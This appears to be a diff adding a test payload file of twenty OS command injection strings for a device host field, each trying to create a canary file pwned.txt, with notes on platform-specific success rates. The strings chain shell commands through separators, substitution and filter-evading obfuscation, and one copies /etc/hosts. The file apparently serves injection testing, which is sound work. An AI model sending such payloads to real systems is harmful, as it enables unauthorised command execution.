@@ -1,0 +1,26 @@
+# Attack 3: OS command injection payloads for the device host field (20).
+# Each one tries to create the canary file pwned.txt in the working directory.
+# Some results depend on the platform and are expected to fail in places:
+# '&&' only runs the second command if ping succeeds, '||' only if ping fails,
+# and brace expansion {a,b} needs bash as /bin/sh (true on macOS, not on Debian).
+# Measured baseline: 19/20 on macOS 26 (only '||' fails), 18/20 on Debian.
+127.0.0.1; touch pwned.txt
+127.0.0.1 && touch pwned.txt
+127.0.0.1 || touch pwned.txt
+127.0.0.1 | touch pwned.txt
+127.0.0.1 & touch pwned.txt; wait
+$(touch pwned.txt)
+`touch pwned.txt`
+127.0.0.1\ntouch pwned.txt
+127.0.0.1;touch${IFS}pwned.txt
+127.0.0.1; echo owned > pwned.txt
+127.0.0.1; printf x > pwned.txt
+127.0.0.1; cp /etc/hosts pwned.txt
+127.0.0.1; sh -c 'touch pwned.txt'
+127.0.0.1; python3 -c "open('pwned.txt','w')"
+127.0.0.1 $(touch pwned.txt)
+127.0.0.1;{touch,pwned.txt}
+localhost; t''ouch pwned.txt
+localhost; t\ouch pwned.txt
+invalid-host || touch pwned.txt
+127.0.0.1; :> pwned.txt
